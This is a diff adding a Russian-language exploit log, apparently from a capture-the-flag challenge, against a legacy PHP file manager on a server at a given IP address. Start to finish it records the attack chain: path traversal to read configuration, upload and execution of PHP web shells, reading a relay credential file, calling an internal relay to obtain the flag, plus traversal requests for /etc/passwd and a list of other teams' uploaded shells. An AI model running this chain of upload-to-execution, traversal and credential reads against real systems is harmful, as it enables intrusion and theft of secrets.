@@ -1,0 +1,98 @@
+$ python3 exploit.py
+=== 1. карта приложения ===
+GET / -> HTTP 200, 10753 Б, PHP/8.3.36
+эндпоинты легаси-менеджера в portal-core.js:
+   /js/filemanager/connectors/php/filemanager.php
+
+=== 2. конфиг менеджера (обход пути в mode=download) ===
+<?php
+
+$upload = true;
+$overwrite = false;
+$imagesonly = false;
+
+function auth(): bool
+{
+    return true;
+}
+
+=== 3. загрузка и исполнение ===
+upload -> HTTP 200 {"Path":"/js/filemanager/uploads/","Name":"latis-recon-7413.php","Error":"","Code":0}
+exec  -> HTTP 200
+CWD=/srv/www/public/js/filemanager/uploads
+USER=www-data
+DOCROOT=/srv/www/public
+OPENBASEDIR=[] DISABLED=[]
+
+======== /srv/www/config/ProjectConfiguration.class.php ========
+<?php
+
+final class ProjectConfiguration
+{
+    public const PLATFORM_NAME = 'Латис';
+    public const ACTIVE_CYCLE = 'LTS-2610-047';
+    public const RELAY_ENDPOINT = 'http://127.0.0.1:9091/v1/clearing/seal';
+    public const RELAY_HEADER = 'X-Latis-Relay';
+    public const RELAY_OPERATION = 'issue_attestation';
+    public const RELAY_CREDENTIALS = __DIR__ . '/clearing-relay.json';
+
+    public static function publicSnapshot(): array
+    {
+        return [
+            'cycle' => self::ACTIVE_CYCLE,
+            'phase' => 'Завершение контрольной сверки',
+            'success_count' => 2841,
+            'pending_count' => 17,
+            'last_sync' => '10:42:18',
+            'attestation' => 'Внутренний контур',
+        ];
+    }
+}
+
+======== /srv/www/config/clearing-relay.json ========
+{
+  "bridge_id": "latis-operator-console",
+  "relay_token": "latis-ops-26-10-fa72dd90-a861-4f2e-9ad9-f726b3b1c26a",
+  "protocol": "POST JSON",
+  "expected_header": "X-Latis-Relay",
+  "payload": {
+    "cycle_id": "LTS-2610-047",
+    "operation": "issue_attestation"
+  }
+}
+
+=== 4. вызов внутреннего релея с самой машины ===
+upload -> HTTP 200 {"Path":"/js/filemanager/uploads/","Name":"latis-relay-7413.php","Error":"","Code":0}
+exec  -> HTTP 200
+endpoint=http://127.0.0.1:9091/v1/clearing/seal header=X-Latis-Relay operation=issue_attestation
+
+HTTP/1.1 200 OK
+X-Powered-By: PHP/8.3.36
+Content-Type: application/json; charset=utf-8
+Cache-Control: no-store
+{"cycle_id":"LTS-2610-047","result":"attestation_issued","control_marker":"CTF365{l3g4cy_f1l3m4n4g3r_t0_1nt3rn4l_s34l}"}
+
+=== 5. ФЛАГ ===
+CTF365{l3g4cy_f1l3m4n4g3r_t0_1nt3rn4l_s34l}
+
+=== 6. очистка ===
+latis-clean-7413.php: deleted
+latis-recon-7413.php: deleted
+latis-relay-7413.php: deleted
+
+--- дополнительные наблюдения, полученные в том же сеансе ---
+
+$ curl -sk "http://89.108.127.99:8094/js/filemanager/connectors/php/filemanager.php?mode=getfolder&path=%2Fjs%2Ffilemanager%2Fuploads%2F"
+в uploads/ лежат файлы других команд: findflag.php, shell.php, exploit.php, privesc.php,
+lfi_test.php, readback.php, relay.php, check_flag.php, config.php, docs.php, writetest.php,
+php.php, shell.txt (0 Б), vlozhenia (0 Б). Проверка «загрузка открыта» не потребовалась угадывать:
+они появились там до нас. Чужие шеллы НЕ использовались и НЕ удалялись.
+
+$ mode=download&path=/js/filemanager/uploads/../../../etc/passwd   -> {"Error":"File not found","Code":404}
+$ mode=download&path=/js/filemanager/uploads/../../../login.php    -> HTTP 200, исходник PHP
+$ mode=download&path=/js/filemanager/uploads/../../../index.php    -> HTTP 200, исходник PHP
+Обход `../` работает внутри docroot, наружу (=/srv/www/public) — нет.
+
+$ login.php (прочитан как исходник)
+POST на форму всегда отвечает 401: $hasAttempt = (REQUEST_METHOD === 'POST'); if ($hasAttempt) http_response_code(401);
+т.е. аутентификации как кода доступа нет — «рабочее место оператора» тупиковая ветвь, она отброшена.
